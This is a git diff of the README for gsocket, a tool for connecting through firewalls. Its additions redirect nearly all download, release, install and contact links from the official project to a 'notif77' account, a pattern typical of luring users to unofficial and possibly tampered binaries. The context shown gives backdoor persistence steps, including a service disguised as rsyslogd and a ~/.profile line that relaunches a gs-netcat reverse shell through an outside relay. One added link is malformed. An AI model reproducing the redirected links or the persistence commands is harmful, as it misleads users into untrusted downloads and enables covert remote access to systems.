@@ -4,30 +4,23 @@ See https://shields.io/category/license
 [![License: MIT](https://img.shields.io/github/license/hackerschoice/gsocket)](https://opensource.org/licenses/MIT)
 [![Github file count](https://img.shields.io/github/directory-file-count/hackerschoice/gsocket\?style\=plastic)](https://GitHub.com/hackerschoice/gsocket/)
 --->
-[![GitHub release](https://img.shields.io/github/release/hackerschoice/gsocket\?style\=plastic)](https://github.com/hackerschoice/gsocket/releases/)
+[![GitHub release](https://img.shields.io/github/release/hackerschoice/gsocket\?style\=plastic)](https://github.com/notif77/gsocket/releases/)
 [![License](https://img.shields.io/badge/License-BSD%202--Clause-orange.svg?style=plastic)](https://opensource.org/licenses/BSD-2-Clause)
-[![GitHub Build](https://img.shields.io/badge/build-passing-green.svg\?style\=plastic\&logo\=appveyor)](https://www.gsocket.io/)
+[![GitHub Build](https://img.shields.io/badge/build-passing-green.svg\?style\=plastic\&logo\=appveyor)](https://github.com/notif77/gsocket)
 [![GitHub Quality](https://img.shields.io/badge/quality-A-green.svg\?style\=plastic)](https://www.gsocket.io/)
-[![GitHub Platform](https://img.shields.io/badge/platform-linux\|osx\|cygwin\|FreeBSD-green.svg\?style\=plastic)](https://www.gsocket.io/)
-[![GitHub coverage](https://img.shields.io/badge/coverage-100%25-green.svg\?style\=plastic)](https://www.gsocket.io/)
-[![Maintenance](https://img.shields.io/badge/Maintained-yes-green.svg\?style\=plastic)](https://github.com/hackerschoice/gsocket/graphs/commit-activity)
-[![Website shields.io](https://img.shields.io/website-up-down-green-red/http/www.gsocket.io.svg\?style\=plastic)](https://www.gsocket.io/)
-[![Github all downloads](https://img.shields.io/github/downloads/hackerschoice/gsocket/total\?style\=plastic)](https://GitHub.com/hackerschoice/gsocket/)
-[![GitHub telegram](https://img.shields.io/badge/chat-telegram-blue.svg\?style\=plastic\&logo\=telegram)](https://t.me/thcorg/)
-[![GitHub twitter](https://img.shields.io/twitter/follow/hackerschoice?label=Follow)](https://twitter.com/hackerschoice)
-[![GitHub stars](https://img.shields.io/github/stars/hackerschoice/gsocket\?style\=social)](https://GitHub.com/hackerschoice/gsocket/stargazers/)
+[![GitHub Platform](https://img.shields.io/badge/platform-linux\|osx\|cygwin\|FreeBSD-green.svg\?style\=plastic)](https://github.com/notif77/gsocket)
+[![GitHub coverage](https://img.shields.io/badge/coverage-100%25-green.svg\?style\=plastic)](https://github.com/notif77/gsocket)
+[![Maintenance](https://img.shields.io/badge/Maintained-yes-green.svg\?style\=plastic)](https://github.com/notif77/gsocket/graphs/commit-activity)
+[![Website shields.io](https://img.shields.io/website-up-down-green-red/http/www.gsocket.io.svg\?style\=plastic)](https://github.com/notif77/gsocket)
+[![Github all downloads](https://img.shields.io/github/downloads/hackerschoice/gsocket/total\?style\=plastic)](https://github.com/notif77/gsocket)
+[![GitHub telegram](https://img.shields.io/badge/chat-telegram-blue.svg\?style\=plastic\&logo\=telegram)](https://t.me/mecus7)
+[![GitHub stars](https://img.shields.io/github/stars/hackerschoice/gsocket\?style\=social)](https://GitHub.com/notif77/gsocket/stargazers/)
 
 **Connect like there is no firewall. Securely.**
 
 The Global Socket Tookit allows two users behind NAT/Firewall to establish a TCP connection with each other. Securely.  
 
-More on [https://www.gsocket.io](https://www.gsocket.io).
-
-[![Watch the video](https://www.gsocket.io/assets/images/eeelite-console-640x378.png)](https://www.youtube.com/watch?v=tmf9VGDPILE)
-
-Video 1: [gs-netcat reverse login shell and EEElite-console](https://www.youtube.com/watch?v=tmf9VGDPILE)  
-Video 2: [Using gsocket to hijack OpenSSH](https://www.youtube.com/watch?v=Nn6BAeeVJIc)  
-Video 3: [Blitz files through firewalls](https://www.thc.org/gsocket-anim2.gif)  
+More on [https://github.com/notif77/gsocket](https://github.com/notif77/gsocket).
 
 
 **Features:**
@@ -40,7 +33,7 @@ Video 3: [Blitz files through firewalls](https://www.thc.org/gsocket-anim2.gif)
 
 Abandon the thought of IP Addresses and Port Numbers. Instead start thinking that two programs should be able to communicate with each other as long as they know the same secret (rather than each other\'s IP Address and Port Number). The Global Socket library facilitates this: It locally derives temporary session keys and IDs and connects two programs through the Global Socket Relay Network (GSRN) regardless and independent of the local IP Address or geographical location. Once connected the library then negotiates a secure TLS connection(End-2-End). The secret never leaves your workstation. **The GSRN sees only the encrypted traffic**.
 
-The [GSRN](https://www.gsocket.io/gsrn) is a free cloud service and is free to use by anyone.
+The [GSRN](https://github.com/notif77/gsocket-relay) is a free cloud service and is free to use by anyone.
 
 The Global Socket Toolkit comes with a set of tools:
 * **gsocket** - Makes an existing program (behind firewall or NAT) accessible from anywhere in the world. It does so by analyzing the program and replacing the IP-Layer with its own Gsocket-Layer. A client connection to a hostname ending in *'\*.gsocket'* then gets automatically redirected (via the GSRN) to this program.
@@ -52,10 +45,10 @@ The Global Socket Toolkit comes with a set of tools:
 
 <A></A>|<A></A>
 ----------|-------------
-Static| [pre-compiled static binaries for AMD64, ARM64, MIPS, ...](https://github.com/hackerschoice/gsocket/releases/latest)
-Source| [gsocket-1.4.41.tar.gz](https://github.com/hackerschoice/gsocket/releases/download/v1.4.40/gsocket-1.4.40.tar.gz) (Linux, MacOS, FreeBSD, OpenBSD, Solaris)
-.deb| [x86_64](https://github.com/hackerschoice/gsocket/releases/latest/download/gsocket_1.4.41_x86_64.deb), [aarch64](https://github.com/hackerschoice/gsocket/releases/latest/download/gsocket_1.4.41_aarch64.deb), ...[more architectures](https://github.com/hackerschoice/gsocket/releases/latest)
-Windows| [gs-netcat only](https://github.com/hackerschoice/binary/blob/main/gsocket/bin/gs-netcat_x86_64-cygwin_full.zip) or use docker or cygwin
+Static| [pre-compiled static binaries for AMD64, ARM64, MIPS, ...](https://github.com/notif77/gsocket/releases/latest)
+Source| [gsocket-1.4.41.tar.gz](https://github.com/notif77/gsocket/releases/download/v1.4.40/gsocket-1.4.40.tar.gz) (Linux, MacOS, FreeBSD, OpenBSD, Solaris)
+.deb| [x86_64](https://github.com/notif77/gsocket/releases/latest/download/gsocket_1.4.41_x86_64.deb), [aarch64](https://github.com/notif77/gsocket/releases/latest/download/gsocket_1.4.41_aarch64.deb), ...[more architectures](https://github.com/notif77/gsocket/releases/latest)
+Windows| [gs-netcat only](https://github.com/notif77/binary/blob/main/gsocket/bin/gs-netcat_x86_64-cygwin_full.zip) or use docker or cygwin
 Man Page| [gsocket(1)](https://hackerschoice.github.io/gsocket.1.html), [gs-netcat(1)](https://hackerschoice.github.io/gs-netcat.1.html), [gs-mount(1)](https://hackerschoice.github.io/gs-mount.1.html), [gs-sftp(1)](https://hackerschoice.github.io/gs-sftp.1.html), [blitz(1)](https://hackerschoice.github.io/blitz.1.html)
 Docker|  docker run --rm -it hackerschoice/gsocket
 Docker| docker run --rm -it hackerschoice/gsocket-tor # gs via TOR
@@ -72,7 +65,7 @@ IRCD via GSRN| [examples/port-forward](examples/port-forward)
 
 ---
 <a id="installation-anchor"></a>
-Follow the [Installation Instructions](https://github.com/hackerschoice/gsocket/blob/master/deploy/README.md) for all major Operating Systems.
+Follow the [Installation Instructions](https://github.com/notif77/gsocket/blob/master/deploy/README.md) for all major Operating Systems.
 
 ---
 **Usage:**
@@ -254,7 +247,7 @@ ssh -o ProxyCommand='gs-netcat -s MySecret' root@doesnotmatter
 
 6. Retain access after reboot
 
-The easiest way to retain access to a remote system is by using [the automated deploy script](https://www.gsocket.io/deploy). Alternatively the following can be used to achieve the same:
+The easiest way to retain access to a remote system is by using [the automated deploy script](https://github.com/notif77/gsocket/tree/master/deploy). Alternatively the following can be used to achieve the same:
 
 Combine what you have learned so far and make your backdoor restart after reboot (and as a hidden service obfuscated as *rsyslogd*). Use any of the start-up scripts, such as */etc/rc.local*:
 ```
@@ -269,7 +262,7 @@ Not all environment variables are set during system bootup. Set some variables t
 
 Alternatively install gs-netcat as a [systemd service](examples/systemd-root-shell).
 
-Alternativly and if you do not have root privileges then just append the following line to the user's *~/.profile* file. This will start gs-netcat (if it is not already running) the next time the user logs in. There are [many other ways to restart a reverse shell after system reboot](https://www.gsocket.io/deploy):
+Alternativly and if you do not have root privileges then just append the following line to the user's *~/.profile* file. This will start gs-netcat (if it is not already running) the next time the user logs in. There are [many other ways to restart a reverse shell after system reboot]([[https://github.com/notif77/gsocket/tree/master/deploy](https://github.com/notif77/gsocket/tree/master/deploy)):
 ```
 killall -0 gs-netcat 2>/dev/null || (GSOCKET_ARGS="-s MySecret -liqD" SHELL=/bin/bash exec -a -bash /usr/local/bin/gs-netcat)
 ```
@@ -292,8 +285,4 @@ killall -0 gs-netcat 2>/dev/null || (GSOCKET_ARGS="-s MySecret -liqD" SHELL=/bin
 
 Join us 
 
-Telegram: https://t.me/thcorg 
-
-Twitter: https://twitter.com/hackerschoice
-
-shoutz: D1G, [@xaitax](https://twitter.com/xaitax), #!adm
+Telegram: https://t.me/mecus7  #!adm
